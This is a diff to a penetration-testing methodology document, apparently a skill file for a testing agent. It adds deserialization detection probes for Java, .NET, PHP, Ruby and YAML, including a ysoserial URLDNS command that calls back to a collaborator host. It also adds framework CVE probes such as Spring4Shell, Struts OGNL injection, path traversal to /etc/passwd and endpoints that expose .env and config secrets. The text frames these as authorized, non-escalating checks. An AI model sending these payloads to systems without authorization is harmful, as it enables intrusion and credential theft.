@@ -359,6 +359,109 @@ open("poc.pkl", "wb").write(pickle.dumps(POC()))
 An interaction on your listener is complete proof of remote code execution. Record the
 Collaborator hit and the upload request in `evidence/`; do not escalate further.
 
+### Per-runtime deserialization probes — safe detection only
+
+The Pickle probe above covers Python. Below are the equivalent safe-detection probes for every
+other common runtime. The rule is the same everywhere: **prove the deserialization surface
+exists, never escalate to code execution.** DNS-only or reflection-based proof. Never use
+RCE gadget chains (CommonsCollections, ObjectDataProvider, Gem::Installer, POP chains, etc.).
+
+**General detection — check first on every target:**
+Any binary/opaque blob in cookies, headers or parameters → decode and check magic bytes.
+A `Content-Type` mismatch (receiving binary when JSON is expected) → serialization probe
+candidate. Stack traces mentioning `deserialize`, `unmarshal`, `unserialize`, `pickle.loads`,
+`Marshal.load` or `ObjectInputStream` → confirmed deserialization surface.
+
+**Java deserialization:**
+
+| Signal | What to look for |
+|--------|------------------|
+| Magic bytes | `rO0AB` (base64) or `ac ed 00 05` (hex) in any parameter, cookie or header |
+| Content-Type | `application/x-java-serialized-object` |
+| Stack traces | `ObjectInputStream`, `readObject`, `readResolve` in error output |
+| JSF ViewState | `javax.faces.ViewState` parameter — decode; check whether encrypted/MAC'd |
+| Common locations | Custom session handling, RMI endpoints, JMX, message queues, JBoss/WebLogic/Tomcat admin channels |
+
+Safe probe — DNS-only ysoserial URLDNS gadget:
+```
+java -jar ysoserial.jar URLDNS http://poc-<epoch>.<collaborator> | base64 -w0
+```
+Inject the base64 output where the magic bytes were found. A DNS interaction on the
+collaborator is complete proof. **Never use CommonsCollections, BeanShell or any command-
+execution gadget.** URLDNS resolves a hostname and nothing else.
+
+**\.NET deserialization:**
+
+| Signal | What to look for |
+|--------|------------------|
+| ViewState | `__VIEWSTATE` parameter (base64). `__VIEWSTATEGENERATOR` present = MAC enabled |
+| BinaryFormatter | `AAEAAAD/////` base64 prefix in any parameter |
+| JSON.NET TypeNameHandling | `$type` property accepted in JSON input |
+| DataContractSerializer | `xmlns:` prefixed XML in request bodies |
+| Tells | `X-AspNet-Version` header, `.aspx` handler, detailed .NET stack traces |
+
+Safe probes:
+```
+# TypeNameHandling detection — error-based
+{"$type":"System.Diagnostics.Process"}
+# → error referencing System.Diagnostics confirms TypeNameHandling is AUTO or higher
+
+# DNS-only proof via System.Uri
+{"$type":"System.Uri","AbsoluteUri":"http://poc-<epoch>.<collaborator>"}
+# → DNS interaction confirms deserialization with type resolution
+```
+**Never use ObjectDataProvider, TypeConfuseDelegate or other RCE gadgets.**
+
+**PHP deserialization:**
+
+| Signal | What to look for |
+|--------|------------------|
+| unserialize() | `O:4:"User":2:{s:` patterns in parameters or cookies |
+| phar:// | File operations that accept user-controlled paths |
+| Tells | `unserialize(): Error` or `Allowed memory size` in error output |
+| Common locations | Session handlers, cached objects, file metadata, shopping carts |
+
+Safe probes:
+```
+# Harmless stdClass instantiation — confirms unserialize() is called
+O:8:"stdClass":0:{}
+
+# phar:// — requires a pre-crafted PHAR polyglot (JPEG header + PHAR manifest)
+# If file operations process phar://upload/image.jpg, metadata is deserialized
+phar://upload/poc.jpg/test
+```
+**Never chain POP gadgets for code execution. Object instantiation proof only.**
+
+**Ruby Marshal:**
+
+| Signal | What to look for |
+|--------|------------------|
+| Magic bytes | `\x04\x08` hex prefix in cookies or parameters (Marshal.dump output) |
+| Rails sessions | `_session_id` cookie containing serialized objects (pre-Rails 4) |
+| Common locations | Session cookies, cached objects, message queues, Sidekiq/Resque payloads |
+
+Safe probe: `Marshal.dump("test")` → base64 → inject where the magic bytes were found.
+If the value is reflected or parsed without error, Marshal.load is confirmed.
+**Never use Gem::Installer, ERB or similar RCE gadgets.**
+
+**Python YAML (yaml.load vs yaml.safe\_load):**
+
+| Signal | What to look for |
+|--------|------------------|
+| Content-Type | `application/x-yaml`, `text/yaml`, `text/x-yaml` |
+| Tells | `yaml.scanner.ScannerError` or `yaml.parser.ParserError` in error responses |
+| Common locations | Config upload endpoints, CI/CD definitions, template engines |
+
+Safe probe:
+```yaml
+# Type tag detection — parsed as boolean True only by yaml.load(), not safe_load()
+!!python/name:builtins.True
+```
+If the server treats it as boolean `True` (not as the literal string), `yaml.load()` is used
+with the full Loader. **Never send `!!python/object/apply:os.system` or any execution tag.**
+
+---
+
 **Decompression bombs / OOM (Parquet, zip, HDF5 chunking):** **describe, do not detonate.**
 Report the missing size/ratio/row limit from the parser's observed behaviour on a small,
 legitimate file plus the absence of a documented cap — never by actually exhausting the host.
@@ -485,6 +588,86 @@ Three rules when using it, because the corpus is a payload dump and this skill i
    negative control, trust boundary, bounded impact — like anything else.
 3. **Class coverage is not a checklist to fire at every target.** Select by discovered
    surface (`methodology.md#adaptive-branches`), not by working down the list.
+
+---
+
+## Component-CVE Verification Probes
+
+The probes below fingerprint AND verify known vulnerability patterns per framework. They are
+arranged by technology, not by bug class, so they complement the class-based probes above.
+Use them after Phase 04 fingerprinting identifies the stack — they are the "what to send"
+counterpart to `methodology.md#component-cve-pipeline`'s "how to think about it".
+
+### Common Framework CVE Patterns
+
+**Spring Boot / Spring Framework:**
+- Spring4Shell (CVE-2022-22965): `class.module.classLoader.URLs%5B0%5D=0` — detect via 400 vs 200
+- Actuator exposure: `/actuator`, `/actuator/env`, `/actuator/heapdump`, `/actuator/mappings`
+- SpEL injection: `${7*7}` in parameters that reach SpEL evaluator
+- Spring Cloud Gateway RCE patterns: `POST /actuator/gateway/routes`
+
+**Apache Struts:**
+- OGNL injection (CVE-2017-5638 pattern): `Content-Type: %{#context...}` — DNS-only
+- Namespace redirect (CVE-2018-11776): action name with OGNL `${...}`
+- DevMode check: `?debug=console`
+
+**WordPress:**
+- Version: `/readme.html`, `/wp-includes/version.php` hash, `<meta name="generator">`
+- Plugin enum: `/wp-content/plugins/<name>/readme.txt` for top 50 vulnerable plugins
+- XML-RPC: `POST /xmlrpc.php` with `system.listMethods` — brute-force, SSRF, pingback
+- REST API user enum: `/wp-json/wp/v2/users`
+
+**Apache HTTP Server:**
+- Path traversal (CVE-2021-41773/42013): `GET /cgi-bin/.%2e/%2e%2e/etc/passwd`
+- mod_proxy SSRF (CVE-2021-40438): `GET /?unix:AAAAAA....|http://internal/`
+
+**Nginx:**
+- Off-by-slash alias traversal: `/assets../etc/passwd` when `alias /var/www/assets/`
+- Merge_slashes (CVE-2019-20372): request smuggling via chunked encoding
+
+**Node.js / Express:**
+- Prototype pollution: `{"__proto__": {"isAdmin": true}}` in JSON body
+- Path traversal in static middleware: `GET /static/../../../etc/passwd`
+- Template injection: `#{7*7}` (Pug), `{{7*7}}` (Handlebars/Mustache/EJS)
+
+**Laravel / PHP:**
+- Debug mode: `/_ignition/health-check`, Telescope `/telescope`
+- ENV exposure: `/.env`, `/storage/logs/laravel.log`
+- Deserialization: `APP_KEY` in `.env` → encrypted session cookie → RCE
+- PHPInfo: `phpinfo()` pages with full config
+
+**Django:**
+- Debug mode: trigger 404 → URL pattern disclosure, trigger 500 → stack trace + settings
+- Admin exposure: `/admin/` with default login
+- Secret key in error: `settings.SECRET_KEY` in debug traceback
+
+**Ruby on Rails:**
+- Console exposure: `/rails/console` (Puma/WEBrick debug)
+- Info routes: `/rails/info/routes`, `/rails/info/properties`
+- Active Storage traversal: `/rails/active_storage/blobs/`
+
+### Version-Agnostic CVE Detection Endpoints
+
+These endpoints indicate vulnerable configurations regardless of exact version:
+
+| Endpoint Pattern | Indicates | Risk |
+|-----------------|-----------|------|
+| `/server-status` | Apache mod_status enabled | Information Disclosure |
+| `/server-info` | Apache mod_info enabled | Information Disclosure |
+| `/.git/HEAD` | Git repository exposed | Source Code Disclosure |
+| `/.svn/entries` | SVN repository exposed | Source Code Disclosure |
+| `/.DS_Store` | macOS metadata exposed | File Listing |
+| `/elmah.axd` | .NET error log viewer | Information Disclosure |
+| `/trace.axd` | .NET trace viewer | Information Disclosure |
+| `/phpinfo.php` | PHP configuration exposed | Information Disclosure |
+| `/wp-config.php.bak` | WordPress config backup | Credential Disclosure |
+| `/.env` | Environment file exposed | Credential Disclosure |
+| `/actuator/env` | Spring environment exposed | Credential Disclosure |
+| `/debug/pprof` | Go profiler exposed | Information Disclosure |
+| `/graphiql` | GraphQL IDE exposed | API Discovery |
+| `/swagger-ui.html` | API docs exposed | API Discovery |
+| `/_cat/indices` | Elasticsearch exposed | Data Access |
+| `/solr/admin` | Solr admin exposed | Data Access |
 
 ---
 
